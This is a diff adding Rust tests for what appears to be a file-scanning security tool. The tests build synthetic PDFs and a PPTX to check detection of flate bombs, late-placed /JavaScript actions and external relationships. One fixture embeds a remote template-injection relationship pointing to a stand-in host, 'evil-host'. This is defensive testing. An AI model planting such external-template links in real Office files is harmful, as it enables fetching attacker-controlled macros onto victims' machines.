@@ -305,3 +305,94 @@ fn text_script_csv_svg_archive_and_pe_fixtures() {
         .iter()
         .any(|f| f.code == "pe_invalid_certificate_table"));
 }
+
+#[test]
+fn pdf_large_image_streams_do_not_false_positive_as_flate_bomb() {
+    let dir = tempdir().unwrap();
+
+    // Large book-style image stream (/Subtype /Image /Filter /FlateDecode) > 4 MiB uncompressed
+    let image_pixels = vec![0x7Fu8; 5 * 1024 * 1024];
+    let compressed_img = zlib_compress(&image_pixels);
+    let mut pdf = Vec::new();
+    pdf.extend_from_slice(
+        b"%PDF-1.7\n1 0 obj << /Type /XObject /Subtype /Image /Width 2000 /Height 2600 /Filter /FlateDecode >>\nstream\n",
+    );
+    pdf.extend_from_slice(&compressed_img);
+    pdf.extend_from_slice(b"\nendstream\nendobj\n%%EOF\n");
+
+    let r = analyze_file(&write_temp(dir.path(), "book_with_images.pdf", &pdf)).unwrap();
+    assert_eq!(
+        r.verdict,
+        Verdict::Clean,
+        "Large PDF image streams should not trigger flate-bomb false positives: {:?}",
+        r.findings
+    );
+    assert!(!r.findings.iter().any(|f| f.code == "pdf_flate_bomb"));
+}
+
+#[test]
+fn pdf_chunked_streaming_detects_payload_past_16mb() {
+    let dir = tempdir().unwrap();
+
+    // ~17.5 MiB PDF book with benign padding followed by /JavaScript near the end
+    let mut big_pdf = Vec::with_capacity(18 * 1024 * 1024);
+    big_pdf.extend_from_slice(b"%PDF-1.7\n1 0 obj << /Type /Catalog /Pages 2 0 R >> endobj\n");
+    let benign_comment = b"% Benign PDF book page filler line 0123456789abcdef\n";
+    let pad_target = 17 * 1024 * 1024;
+    while big_pdf.len() < pad_target {
+        big_pdf.extend_from_slice(benign_comment);
+    }
+    big_pdf.extend_from_slice(
+        b"99 0 obj << /Type /Action /S /JavaScript /JS (app.alert('late')) >> endobj\n%%EOF\n",
+    );
+
+    let r = analyze_file(&write_temp(dir.path(), "huge_book.pdf", &big_pdf)).unwrap();
+    assert!(
+        r.verdict >= Verdict::Suspicious,
+        "Chunked streaming should catch /JavaScript past 16 MiB: {:?}",
+        r.findings
+    );
+    assert!(r.findings.iter().any(|f| f.code == "pdf_javascript"));
+}
+
+#[test]
+fn office_priority_rels_and_macros_survive_huge_xml() {
+    let dir = tempdir().unwrap();
+
+    // Build a >28 MiB uncompressed PPTX (8 x ~4 MiB compressed slides) with external .rels placed LAST
+    let slide_chunk = "<p:sp><p:txBody><a:p><a:r><a:t>Quarter Review Slide Data</a:t></a:r></a:p></p:txBody></p:sp>"
+        .repeat(43_000); // ~3.9 MiB per slide
+    let slide_bytes = slide_chunk.as_bytes();
+    let rels = br#"<?xml version="1.0" encoding="UTF-8"?><Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="\\evil-host\share\tmpl.dotm" TargetMode="External"/></Relationships>"#;
+
+    let mut pptx_buf = Vec::new();
+    {
+        let mut zw = ZipWriter::new(std::io::Cursor::new(&mut pptx_buf));
+        let opts = SimpleFileOptions::default();
+        zw.start_file("[Content_Types].xml", opts).unwrap();
+        zw.write_all(b"<Types></Types>").unwrap();
+        for idx in 1..=8 {
+            zw.start_file(format!("ppt/slides/slide{}.xml", idx), opts)
+                .unwrap();
+            zw.write_all(slide_bytes).unwrap();
+        }
+        zw.start_file("ppt/_rels/settings.xml.rels", opts).unwrap();
+        zw.write_all(rels).unwrap();
+        zw.finish().unwrap();
+    }
+
+    let r = analyze_file(&write_temp(dir.path(), "huge_deck.pptx", &pptx_buf)).unwrap();
+    assert!(
+        r.verdict >= Verdict::Suspicious,
+        "High-risk .rels placed after huge slide XML must still be flagged: {:?}",
+        r.findings
+    );
+    assert!(r
+        .findings
+        .iter()
+        .any(|f| f.code == "office_external_relationship"));
+    assert!(r
+        .findings
+        .iter()
+        .any(|f| f.code == "office_xml_budget_reached"));
+}
